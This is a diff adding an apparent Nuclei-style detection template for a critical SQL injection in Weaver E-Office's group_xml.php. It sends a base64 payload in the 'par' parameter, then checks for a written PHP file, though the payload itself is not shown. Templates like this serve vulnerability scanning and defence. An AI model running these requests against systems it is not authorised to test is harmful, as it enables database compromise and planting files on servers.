@@ -1,0 +1,34 @@
+id: weaver-group-xml-sqli
+info:
+  name: OA E-Office group_xml.php - SQL Injection
+  severity: critical
+  tags:
+  - weaver
+  - e-office
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'GET /inc/group_user_list/group_xml.php?par={{base64(payload)}} HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  - 'GET /{{filename}}.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - '{{md5(string)}}'
+  - type: status
+    status:
+    - 200
